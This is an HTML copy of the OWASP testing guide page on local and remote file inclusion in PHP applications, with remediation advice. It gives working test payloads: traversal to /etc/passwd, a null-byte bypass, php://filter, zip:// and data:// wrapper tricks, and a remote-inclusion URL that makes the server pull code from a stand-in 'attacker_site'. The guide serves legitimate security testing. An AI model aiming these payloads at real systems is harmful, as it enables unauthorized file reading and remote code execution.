@@ -1,0 +1,105 @@
+<meta charset=utf-8><meta name=viewport content='width=device-width'><meta name=color-scheme content='light dark'><meta http-equiv=Content-Security-Policy content="script-src 'none'"><style>body{font:16px/1.6 system-ui;max-width:52rem;margin:auto;padding:1rem}pre{overflow:auto}table{border-collapse:collapse}td,th{border:1px solid #888;padding:4px}</style><h1 id="file-inclusion">File Inclusion</h1>
+<h2 id="summary">Summary</h2>
+<p>The File Inclusion vulnerability allows an attacker to include a file, usually exploiting a "dynamic file inclusion" mechanism implemented in the target application. The vulnerability occurs due to the use of user-supplied input without proper validation.</p>
+<p>This can lead to something as simple as outputting the contents of the file, but it can also lead to:</p>
+<ul>
+<li>Code execution on the web server</li>
+<li>Code execution on the client-side such as JavaScript which can lead to other attacks such as cross site scripting (XSS)</li>
+<li>Denial of Service (DoS)</li>
+<li>Sensitive Information Disclosure</li>
+</ul>
+<p>Local File Inclusion (LFI) is the process of including files that are already present on the server through exploitation of vulnerable inclusion procedures implemented in the application. For example, this vulnerability occurs when a page receives input that is a path to a local file. This input is not properly sanitized, allowing directory traversal characters to be injected (such as <code>../</code> -- see <a href="../09-Authorization/01-Directory_Traversal_File_Include.html">Directory Traversal and File Include</a>).</p>
+<p>Remote File Inclusion (RFI) is the process of including files from remote sources through exploitation of vulnerable inclusion procedures implemented in the application. For example, this vulnerability occurs when a page receives input that is the URL to a remote file. This input is not properly sanitized, allowing external URLs to be injected.</p>
+<p>In both cases, although most examples point to vulnerable PHP scripts, keep in mind that it is also common in other technologies such as JSP and ASP.</p>
+<p>This test and <a href="../09-Authorization/01-Directory_Traversal_File_Include.html">Directory Traversal and File Include</a> overlap, but have different scopes:</p>
+<ul>
+<li>Path traversal and unauthorized access to files are covered in Directory Traversal and File Include.</li>
+<li>Exploiting a dynamic file inclusion mechanism, which can lead to code execution, is covered here.</li>
+<li>LFI often involves both weaknesses, so follow both tests where they apply.</li>
+</ul>
+<h2 id="test-objectives">Test Objectives</h2>
+<ul>
+<li>Identify file inclusion points.</li>
+<li>Assess the severity or potential impact of the vulnerabilities.</li>
+</ul>
+<h2 id="how-to-test">How to Test</h2>
+<h3 id="local-file-inclusion">Local File Inclusion</h3>
+<p>Since LFI occurs when paths passed to <code>include</code> statements are not properly sanitized, in a black-box testing approach, look for functionality that accepts file names/paths as parameters.</p>
+<p>Consider the following example:</p>
+<p><code>https://vulnerable_host/preview.php?file=example.html</code></p>
+<p>This looks to be a promising place to try LFI. If the application does not select the appropriate page given in the <code>file</code> parameter and instead directly includes the input, it is possible to include arbitrary files from the server.</p>
+<p>A typical proof-of-concept exploit would be to attempt to load the <code>passwd</code> file with:</p>
+<p><code>https://vulnerable_host/preview.php?file=../../../../etc/passwd</code></p>
+<p>If the above mentioned conditions are met, an attacker would see something like the following included in the response:</p>
+<pre><code class="language-bash">root:x:0:0:root:/root:/bin/bash
+bin:x:1:1:bin:/bin:/sbin/nologin
+daemon:x:2:2:daemon:/sbin:/sbin/nologin
+alex:x:500:500:alex:/home/alex:/bin/bash
+margo:x:501:501::/home/margo:/bin/bash
+...
+</code></pre>
+<p>Even when such a vulnerability exists, its exploitation could be more complex in real life scenarios. Consider the following piece of code:</p>
+<pre><code class="language-php">&lt;?php include($_GET['file'].&quot;.php&quot;); ?&gt;
+</code></pre>
+<p>Simple substitution with a random filename would not work as the postfix <code>.php</code> is appended to the provided input. In order to bypass it, a tester can use several techniques to get the expected exploitation.</p>
+<h4 id="null-byte-injection">Null Byte Injection</h4>
+<p>The <code>null character</code> (also known as <code>null terminator</code> or <code>null byte</code>) is a control character with the value zero present in many character sets that is being used as a reserved character to mark the end of a string. Once used, any character after this special byte will be ignored. Commonly the way to inject this character would be with the URL encoded string <code>%00</code> by appending it to the requested path. In the previous sample, performing a request to <code>https://vulnerable_host/preview.php?file=../../../../etc/passwd%00</code> would ignore the <code>.php</code> extension being added to the input filename, returning to an attacker a list of basic users as a result of a successful exploitation.</p>
+<h4 id="path-and-dot-truncation">Path and Dot Truncation</h4>
+<p>Most PHP installations have a filename limit of 4096 bytes. If any given filename is longer than that length, PHP simply truncates it, discarding any additional characters. Abusing this behavior makes it possible to make the PHP engine ignore the <code>.php</code> extension by moving it out of the 4096 bytes limit. When this happens, no error is triggered; the additional characters are simply dropped and PHP continues its execution normally.</p>
+<p>This bypass would commonly be combined with other logic bypass strategies such as encoding part of the file path with Unicode encoding, the introduction of double encoding, or any other input that would still represent the valid desired filename.</p>
+<h4 id="php-wrappers">PHP Wrappers</h4>
+<p>Local File Inclusion vulnerabilities are commonly seen as read only vulnerabilities that an attacker can use to read sensitive data from the server hosting the vulnerable application. However, in some specific implementations this vulnerability can be used to upgrade the attack <a href="https://corben.io/blog/17-01-01-zip-to-rce-lfi">from LFI to Remote Code Execution</a> vulnerabilities that could potentially fully compromise the host.</p>
+<p>This enhancement is common when an attacker could be able to combine the <a href="https://www.invicti.com/blog/web-security/php-stream-wrappers">LFI vulnerability with certain PHP wrappers</a>.</p>
+<p>A wrapper is a code that surrounds other code to perform some added functionality. PHP implements many <a href="https://www.php.net/manual/en/wrappers.php">built-in wrappers</a> to be used with file system functions. Once their usage is detected during the testing process of an application, it's a good practice to try to abuse it to identify the real risk of the detected weakness(es). Below is a list with the most commonly used wrappers, even though you should consider that it is not exhaustive and at the same time it is possible to register custom wrappers that if employed by the target, would require a deeper adhoc analysis.</p>
+<h5 id="php-filter">PHP Filter</h5>
+<p>Used to access the local file system; this is a case insensitive wrapper that provides the capability to apply filters to a stream at the time of opening a file. This wrapper can be used to get content of a file preventing the server from executing it. For example, allowing an attacker to read the content of PHP files to get source code to identify sensitive information such as credentials or other exploitable vulnerabilities.</p>
+<p>The wrapper can be used like <code>php://filter/convert.base64-encode/resource=FILE</code> where <code>FILE</code> is the file to retrieve. As a result of the usage of this execution, the content of the target file would be read, encoded to base64 (this is the step that prevents the execution server-side), and returned to the User-Agent.</p>
+<h5 id="php-zip">PHP ZIP</h5>
+<p>In PHP 7.2.0, the <code>zip://</code> wrapper was introduced to manipulate <code>zip</code> compressed files. This wrapper expects the following parameter structure: <code>zip:///filename_path#internal_filename</code>. The <code>filename_path</code> is the path to the malicious ZIP archive and <code>internal_filename</code> is the path of the malicious file placed inside the processed ZIP file. During the exploitation, it's common that the <code>#</code> would be encoded with its URL encoded value <code>%23</code>.</p>
+<p>Abuse of this wrapper could allow an attacker to design a malicious ZIP file that could be uploaded to the server, for example as an avatar image or using any file upload system available on the target site (the <code>php:zip://</code> wrapper does not require the ZIP file to have any specific extension) to be executed by the LFI vulnerability.</p>
+<p>In order to test this vulnerability, the following procedure could be followed to attack the previous code example provided.</p>
+<ol>
+<li>Create the PHP file to be executed, for example with the content <code>&lt;?php phpinfo(); ?&gt;</code> and save it as <code>code.php</code>.</li>
+<li>Compress it as a new ZIP file called <code>target.zip</code>.</li>
+<li>Rename the <code>target.zip</code> file to <code>target.jpg</code> to bypass the extension validation and upload it to the target website as your avatar image.</li>
+<li>Supposing that the <code>target.jpg</code> file is stored locally on the server to the <code>../avatar/target.jpg</code> path, exploit the vulnerability with the PHP ZIP wrapper by injecting the following payload to the vulnerable URL: <code>zip://../avatar/target.jpg%23code</code> (remember that <code>%23</code> corresponds to <code>#</code>).</li>
+</ol>
+<p>Since in this sample the <code>.php</code> extension is concatenated to the payload, the request to <code>https://vulnerable_host/preview.php?file=zip://../avatar/target.jpg%23code</code> will result in the execution of the <code>code.php</code> file existing in the malicious ZIP file.</p>
+<h5 id="php-data">PHP Data</h5>
+<p>Available since PHP 5.2.0, this wrapper expects the following usage: <code>data://text/plain;base64,BASE64_STR</code> where <code>BASE64_STR</code> is expected to be the base64 encoded content of the file to be processed. It's important to consider that this wrapper would only be available if the option <code>allow_url_include</code> would be enabled.</p>
+<p>In order to test for LFI using this wrapper, the code to be executed should be base64 encoded. For example, <code>&lt;?php phpinfo(); ?&gt;</code> would be encoded as: <code>PD9waHAgcGhwaW5mbygpOyA/Pg==</code> and the payload would be represented as: <code>data://text/plain;base64,PD9waHAgcGhwaW5mbygpOyA/Pg==</code>.</p>
+<h5 id="php-expect">PHP Expect</h5>
+<p>This wrapper, which is not enabled by default, provides access to processes <code>stdio</code>, <code>stdout</code>, and <code>stderr</code>. Given in the format <code>expect://command</code>, the server would execute the provided command using <code>BASH</code> and return the result.</p>
+<h3 id="remote-file-inclusion">Remote File Inclusion</h3>
+<p>Since RFI occurs when URLs passed to <code>include</code> statements are not properly sanitized, in a black-box testing approach, look for scripts that take filenames as parameters. Consider the following PHP example:</p>
+<pre><code class="language-php">$incfile = $_REQUEST[&quot;file&quot;];
+include($incfile.&quot;.php&quot;);
+</code></pre>
+<p>In this example the path is extracted from the HTTP request and no input validation is done (for example, by checking the input against an allow list), so this snippet of code is vulnerable to this type of attack. Consider the following URL:</p>
+<p><code>https://vulnerable_host/vuln_page.php?file=https://attacker_site/malicous_page</code></p>
+<p>In this case the remote file is going to be included and any code contained in it is going to be run by the server.</p>
+<p>If the application fetches the URL but does not include or run the response, the parameter can still be vulnerable to <a href="23-Server-Side_Request_Forgery.html">Server-Side Request Forgery</a>.</p>
+<h2 id="related-test-cases">Related Test Cases</h2>
+<ul>
+<li><a href="../09-Authorization/01-Directory_Traversal_File_Include.html">Directory Traversal and File Include</a></li>
+<li><a href="23-Server-Side_Request_Forgery.html">Server-Side Request Forgery</a></li>
+</ul>
+<h2 id="remediation">Remediation</h2>
+<p>The most effective solution to eliminate file inclusion vulnerabilities is to avoid passing user-submitted input to any filesystem/framework API. If this is not possible, the application can maintain an allow list of files that may be included by the page, and then use an identifier (for example, the index number) to access the selected file. Any request containing an invalid identifier should be rejected so that there is no opportunity for malicious users to manipulate the path.
+Check out the <a href="https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html">File Upload Cheat Sheet</a> for good security practices on this topic.</p>
+<h2 id="tools">Tools</h2>
+<ul>
+<li><a href="https://www.zaproxy.org">Zed Attack Proxy (ZAP)</a></li>
+<li><a href="https://github.com/ffuf/ffuf">ffuf</a>, to fuzz inclusion parameters with traversal and wrapper wordlists</li>
+<li><a href="https://github.com/synacktiv/php_filter_chain_generator">php_filter_chain_generator</a>, to build <code>php://filter</code> chains that turn a local file inclusion into code execution</li>
+</ul>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://en.wikipedia.org/wiki/File_inclusion_vulnerability">Wikipedia</a></li>
+<li><a href="https://en.wikipedia.org/wiki/Null_character">Null character</a></li>
+<li><a href="https://owasp.org/www-community/attacks/Unicode_Encoding">Unicode Encoding</a></li>
+<li><a href="https://owasp.org/www-community/Double_Encoding">Double Encoding</a></li>
+<li><a href="https://www.php.net/manual/en/wrappers.php">PHP Supported Protocols and Wrappers</a></li>
+<li><a href="https://www.rfc-editor.org/rfc/rfc2397">RFC 2397 - The "data" URL scheme</a></li>
+<li><a href="https://en.wikipedia.org/wiki/Remote_File_Inclusion">Wikipedia: "Remote File Inclusion"</a></li>
+</ul><hr><small>From github.com/OWASP/wstg, CC BY-SA 4.0. Converted to HTML; images removed.</small>
